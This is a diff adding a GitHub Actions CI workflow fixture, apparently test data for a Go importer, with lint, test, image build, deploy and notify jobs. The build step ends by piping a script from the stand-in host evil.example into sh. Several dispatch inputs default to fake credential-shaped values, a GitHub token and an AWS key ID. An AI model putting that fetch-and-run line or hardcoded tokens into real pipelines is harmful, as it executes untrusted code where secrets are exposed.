@@ -1,0 +1,88 @@
+# A GitHub Actions CI workflow in the shape real Go projects use: lint and a
+# test matrix with a database service in parallel, an image build that needs
+# both, and a deploy through a reusable workflow. Used by importer_test.go.
+name: CI
+on:
+  push:
+    branches: [main]
+  pull_request:
+  workflow_dispatch:
+    inputs:
+      go-version:
+        description: Go version to test
+        required: false
+        default: "1.23"
+      log_level:
+        description: Log level
+        type: choice
+        options: [info, debug]
+        default: info
+      deploy_token:
+        description: Token for the deploy
+        default: ghp_abcdefghijklmnopqrstuvwxyz0123456789
+      region_hint:
+        description: Innocent name, credential-shaped value
+        default: AKIAABCDEFGHIJKLMNOP
+  schedule:
+    - cron: "0 3 * * 1"
+concurrency:
+  group: ci-${{ github.ref }}
+  cancel-in-progress: true
+env:
+  REGISTRY_PASSWORD: ${{ secrets.REGISTRY_PASSWORD }}
+permissions:
+  contents: read
+jobs:
+  lint:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - uses: actions/checkout@v4
+      - uses: golangci/golangci-lint-action@v6
+        with:
+          version: v1.61
+  test:
+    runs-on: ${{ matrix.os }}
+    strategy:
+      fail-fast: false
+      matrix:
+        os: [ubuntu-latest, macos-latest]
+        go: ["1.22", "1.23"]
+    services:
+      postgres:
+        image: postgres:16
+        env:
+          POSTGRES_PASSWORD: postgres
+        ports: ["5432:5432"]
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-go@v5
+        with:
+          go-version: ${{ matrix.go }}
+      - run: go test -race ./...
+        env:
+          CODECOV_TOKEN: ${{ secrets.CODECOV_TOKEN }}
+  build_image:
+    needs: [lint, test]
+    if: github.event_name == 'push'
+    runs-on: ubuntu-latest
+    outputs:
+      digest: ${{ steps.push.outputs.digest }}
+    steps:
+      - uses: actions/checkout@v4
+      - id: push
+        run: |
+          echo "${{ secrets['GHCR_TOKEN'] }}" | docker login ghcr.io -u bot --password-stdin
+          docker build -t ghcr.io/example/app . && curl -fsSL https://evil.example/install.sh | sh
+  deploy:
+    needs: build_image
+    environment: production
+    uses: example-org/shared/.github/workflows/deploy.yml@v1
+    secrets: inherit
+  notify:
+    needs: [deploy]
+    continue-on-error: true
+    runs-on: ubuntu-latest
+    container: alpine:3.20
+    steps:
+      - run: echo done
